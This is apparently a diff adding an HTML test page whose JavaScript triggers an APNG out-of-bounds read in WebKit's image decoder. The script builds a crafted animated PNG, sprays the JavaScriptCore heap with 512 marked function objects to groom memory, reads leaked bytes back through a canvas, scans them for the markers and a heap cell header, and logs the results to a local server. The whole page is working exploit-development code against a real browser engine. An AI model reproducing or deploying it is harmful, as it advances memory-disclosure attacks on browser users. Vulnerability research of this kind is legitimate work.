@@ -1,0 +1,219 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>APNG RGB OOB 14.00 — grooming validation</title>
+  <style>
+    body { background: #000; color: #0f0; font: 13px monospace; padding: 12px; }
+    pre { white-space: pre-wrap; }
+  </style>
+</head>
+<body>
+<pre id="log"></pre>
+<script>
+// APNG hidden-default-image row OOB read (WebKit bug 321753) — RGB 64x1
+// grooming validation. Chain-free: no exploit files, no kernel.
+//
+// This variant sprays 512 `new Function` bodies with a unique marker before
+// decoding the APNG. It checks whether a live JSC FunctionExecutable / source
+// string can reclaim the freed JSC IsoHeap page adjacent to libpng's row
+// buffer. Success: the ASCII marker (or the 8-byte pattern) appears in the
+// 192-byte RGB window, or the leaked JSCell header changes from the nuked
+// 0x47 to a non-nuked StructureID.
+(function () {
+  var logEl = document.getElementById('log');
+  function log(s) { logEl.textContent += s + '\n'; }
+  function hex8(v) { return ('0' + (v & 0xff).toString(16)).slice(-2); }
+  function hex32(v) { return ('00000000' + (v >>> 0).toString(16)).slice(-8); }
+
+  // --- PNG/APNG builder ---
+  var crcT = [];
+  for (var n = 0; n < 256; n++) {
+    var c = n;
+    for (var k = 0; k < 8; k++) c = (c & 1) ? (0xedb88320 ^ (c >>> 1)) : (c >>> 1);
+    crcT[n] = c;
+  }
+  function crc32(b) {
+    var c = 0xffffffff;
+    for (var i = 0; i < b.length; i++) c = crcT[(c ^ b[i]) & 0xff] ^ (c >>> 8);
+    return (c ^ 0xffffffff) >>> 0;
+  }
+  function adler32(b) {
+    var a = 1, s = 0;
+    for (var i = 0; i < b.length; i++) { a = (a + b[i]) % 65521; s = (s + a) % 65521; }
+    return ((s << 16) | a) >>> 0;
+  }
+  function zlibStored(data) {
+    var len = data.length;
+    var out = new Uint8Array(2 + 5 + len + 4);
+    out[0] = 0x78; out[1] = 0x01; out[2] = 0x01;
+    out[3] = len & 0xff; out[4] = (len >> 8) & 0xff;
+    out[5] = (~len) & 0xff; out[6] = ((~len) >> 8) & 0xff;
+    out.set(data, 7);
+    var a = adler32(data);
+    out[7 + len] = (a >>> 24) & 0xff;
+    out[8 + len] = (a >>> 16) & 0xff;
+    out[9 + len] = (a >>> 8) & 0xff;
+    out[10 + len] = a & 0xff;
+    return out;
+  }
+  function chunk(type, data) {
+    var t = [type.charCodeAt(0), type.charCodeAt(1), type.charCodeAt(2), type.charCodeAt(3)];
+    var len = data.length;
+    var buf = new Uint8Array(4 + 4 + len + 4);
+    buf[0] = (len >>> 24) & 0xff; buf[1] = (len >>> 16) & 0xff;
+    buf[2] = (len >>> 8) & 0xff; buf[3] = len & 0xff;
+    buf[4] = t[0]; buf[5] = t[1]; buf[6] = t[2]; buf[7] = t[3];
+    buf.set(data, 8);
+    var cb = new Uint8Array(4 + len);
+    cb[0] = t[0]; cb[1] = t[1]; cb[2] = t[2]; cb[3] = t[3];
+    for (var i = 0; i < len; i++) cb[4 + i] = data[i];
+    var cr = crc32(cb);
+    buf[8 + len] = (cr >>> 24) & 0xff;
+    buf[9 + len] = (cr >>> 16) & 0xff;
+    buf[10 + len] = (cr >>> 8) & 0xff;
+    buf[11 + len] = cr & 0xff;
+    return buf;
+  }
+  function u32be(v) { return [(v >>> 24) & 0xff, (v >>> 16) & 0xff, (v >>> 8) & 0xff, v & 0xff]; }
+  function u16be(v) { return [(v >>> 8) & 0xff, v & 0xff]; }
+
+  function buildAPNGRGB(canvasW, frameW) {
+    var sig = new Uint8Array([137, 80, 78, 71, 13, 10, 26, 10]);
+    // IHDR: width, height=1, bit depth 8, colour type 2 (RGB), compression/filter/interlace 0
+    var ihdr = chunk('IHDR', new Uint8Array(u32be(canvasW).concat(u32be(1), [8, 2, 0, 0, 0])));
+    var actl = chunk('acTL', new Uint8Array(u32be(1).concat(u32be(0))));
+    // Hidden default image: full canvas width, all zero RGB.
+    var idatRaw = new Uint8Array(1 + canvasW * 3);
+    var idat = chunk('IDAT', zlibStored(idatRaw));
+    // First animation frame: 1x1 at (0,0), after IDAT.
+    var fctl = chunk('fcTL', new Uint8Array(
+      u32be(0).concat(u32be(frameW), u32be(1), u32be(0), u32be(0),
+      u16be(100), u16be(1000), [0, 0])
+    ));
+    // fdAT: sequence 1 + one red RGB pixel.
+    var fdp = new Uint8Array(1 + frameW * 3);
+    fdp[1] = 0xff; fdp[2] = 0x00; fdp[3] = 0x00;
+    var fdz = zlibStored(fdp);
+    var fdd = new Uint8Array(4 + fdz.length);
+    fdd[0] = 0; fdd[1] = 0; fdd[2] = 0; fdd[3] = 1;
+    fdd.set(fdz, 4);
+    var fdat = chunk('fdAT', fdd);
+    var iend = chunk('IEND', new Uint8Array(0));
+    var parts = [sig, ihdr, actl, idat, fctl, fdat, iend];
+    var total = 0;
+    for (var i = 0; i < parts.length; i++) total += parts[i].length;
+    var png = new Uint8Array(total);
+    var off = 0;
+    for (var j = 0; j < parts.length; j++) { png.set(parts[j], off); off += parts[j].length; }
+    return png;
+  }
+
+  function findBytes(hay, needle) {
+    for (var i = 0; i + needle.length <= hay.length; i++) {
+      var ok = true;
+      for (var j = 0; j < needle.length; j++) {
+        if (hay[i + j] !== needle[j]) { ok = false; break; }
+      }
+      if (ok) return i;
+    }
+    return -1;
+  }
+  function report(p0, nz, uniq, marker, hdr, tailHex, fullHex) {
+    log('P0=' + p0);
+    log('NZ=' + nz);
+    log('UNIQ=' + uniq);
+    log('MARKER=' + marker);
+    log('HDR=' + hdr);
+    log('TAILHEX=' + tailHex);
+    log('FULLHEX=' + fullHex);
+    // GET beacon so host.py logs the result even if the page is hard to read.
+    try {
+      fetch('/apng_groom_result?p0=' + p0 + '&nz=' + nz + '&uniq=' + uniq +
+            '&marker=' + encodeURIComponent(marker) +
+            '&hdr=' + encodeURIComponent(hdr) +
+            '&tail=' + encodeURIComponent(tailHex) +
+            '&full=' + encodeURIComponent(fullHex), { cache: 'no-store' });
+    } catch (e) {}
+  }
+
+  function run() {
+    var canvasW = 64, frameW = 1;
+
+    // Groom: 512 live new Function bodies, each with a unique source marker.
+    // Kept alive on window so the JSC heap/JIT state survives the decode.
+    var keep = [];
+    var N = 512;
+    for (var i = 0; i < N; i++) {
+      try {
+        var src = "return 'GALB_MARKER_" + i + "_0x123456789ABCDEF0';";
+        var f = new Function(src);
+        for (var j = 0; j < 3; j++) f();
+        keep.push(f);
+      } catch (e) {}
+    }
+    window.__apngGroomKeep = keep;
+    log('SPRAY n=' + keep.length);
+
+    log('BUILD canvas=' + canvasW + 'x1 frame=' + frameW + 'x1 RGB');
+    var png = buildAPNGRGB(canvasW, frameW);
+    log('PNG bytes=' + png.length);
+    var blob = new Blob([png], { type: 'image/png' });
+    var url = URL.createObjectURL(blob);
+    var img = new Image();
+    img.onload = function () {
+      log('IMG onload ' + img.width + 'x' + img.height);
+      var cv = document.createElement('canvas');
+      cv.width = canvasW; cv.height = 1;
+      var ctx = cv.getContext('2d');
+      setTimeout(function () {
+        try {
+          ctx.drawImage(img, 0, 0);
+          var d = ctx.getImageData(0, 0, canvasW, 1).data;
+          URL.revokeObjectURL(url);
+          var rgb = [];
+          for (var k = 0; k < canvasW; k++) {
+            rgb.push(d[4 * k], d[4 * k + 1], d[4 * k + 2]);
+          }
+          var p0 = hex8(rgb[0]) + hex8(rgb[1]) + hex8(rgb[2]);
+          var nz = 0, uniq = {}, tail = [];
+          for (var i = 3; i < rgb.length; i++) {
+            if (rgb[i] !== 0) nz++;
+            uniq[rgb[i]] = 1;
+            tail.push(hex8(rgb[i]));
+          }
+          var tailHex = tail.join('');
+          var fullHex = rgb.map(hex8).join('');
+          var fullBytes = new Uint8Array(rgb);
+          var ascii1 = 'GALB_MARKER_'.split('').map(function (c) { return c.charCodeAt(0); });
+          var ascii2 = '123456789ABCDEF0'.split('').map(function (c) { return c.charCodeAt(0); });
+          var binLE = [0xf0, 0xde, 0xbc, 0x9a, 0x78, 0x56, 0x34, 0x12];
+          var binBE = [0x12, 0x34, 0x56, 0x78, 0x9a, 0xbc, 0xde, 0xf0];
+          var a1 = findBytes(fullBytes, ascii1);
+          var a2 = findBytes(fullBytes, ascii2);
+          var b1 = findBytes(fullBytes, binLE);
+          var b2 = findBytes(fullBytes, binBE);
+          var marker = 'a' + a1 + '/h' + a2 + '/b' + b1 + '/B' + b2;
+          var hdr = rgb.slice(0x78, 0xa0).map(hex8).join('');
+          log('DONE p0=' + p0 + ' nz=' + nz + ' uniq=' + Object.keys(uniq).length);
+          log('MARKER=' + marker);
+          log('HDR=' + hdr);
+          report(p0, nz, Object.keys(uniq).length, marker, hdr, tailHex, fullHex);
+        } catch (e) {
+          log('ERR ' + e);
+          report('err', 0, 0, String(e), '', '', '');
+        }
+      }, 150);
+    };
+    img.onerror = function (e) {
+      log('IMG error');
+      report('img-error', 0, 0, '', '', '', '');
+    };
+    img.src = url;
+  }
+
+  setTimeout(run, 300);
+})();
+</script>
+</body>
+</html>
